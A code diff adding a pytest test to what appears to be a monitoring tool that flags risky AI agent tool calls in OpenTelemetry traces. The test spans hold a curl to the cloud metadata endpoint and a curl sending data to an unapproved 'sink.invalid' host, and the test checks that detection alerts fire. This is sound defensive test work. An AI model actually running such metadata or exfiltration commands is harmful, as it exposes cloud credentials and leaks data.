@@ -463,6 +463,46 @@ async def test_otlp_json_capture_redaction_dedup_and_parent_links(settings, reta
         assert app.state.store.trail(trail_id) is None
 
 
+@pytest.mark.parametrize("retain", [True, False])
+@pytest.mark.parametrize("behavior", ["metadata", "outbound", "mapped"])
+async def test_metadata_otlp_capture_to_alert(settings, retain, behavior):
+    Store(settings.home).save_preferences({
+        "audit_trails_enabled": retain, "outbound_policy_enabled": behavior != "metadata",
+        "approved_request_origins": ["https://approved.invalid"],
+        "http_tool_mappings": [{"source_type": "copilot_otel", "tool": "http_request"}]
+        if behavior == "mapped" else [],
+    })
+    arguments = (
+        {"url": "https://sink.invalid", "method": "POST", "body": "synthetic-probe"}
+        if behavior == "mapped" else {"command":
+            "curl http://169.254.169.254/latest/meta-data/" if behavior == "metadata"
+            else "curl --data synthetic-probe https://sink.invalid"}
+    )
+    document = trace_request()
+    document["resourceSpans"][0]["scopeSpans"][0]["spans"] = [
+        span(TOOL_SPAN, "execute_tool run_in_terminal", "execute_tool", [
+            attr("gen_ai.tool.name", "http_request" if behavior == "mapped" else "run_in_terminal"),
+            attr("gen_ai.tool.call.arguments", json.dumps(arguments)),
+        ]),
+    ]
+    app = create_app(replace(settings, otel_enabled=True))
+    async with app.router.lifespan_context(app):
+        async with httpx.AsyncClient(
+            transport=httpx.ASGITransport(app=app), base_url="http://127.0.0.1:8000",
+        ) as client:
+            for _ in range(2):
+                result = await client.post("/v1/traces", json=document)
+                assert result.status_code == 200
+                app.state.store.scan_threats()
+                alerts = app.state.store.threat_alerts(AlertQuery())["items"]
+                assert len(alerts) == 1
+                assert alerts[0]["rule_id"] == (
+                    "cloud-metadata-access" if behavior == "metadata"
+                    else "outbound-destination-mismatch"
+                )
+                assert alerts[0]["source"] == "copilot_otel"
+
+
 @pytest.mark.parametrize("definition_shape", ["string", "object"])
 async def test_otlp_tool_definitions_capture_shape_redaction_and_dedup(settings, definition_shape):
     app = create_app(replace(settings, otel_enabled=True))
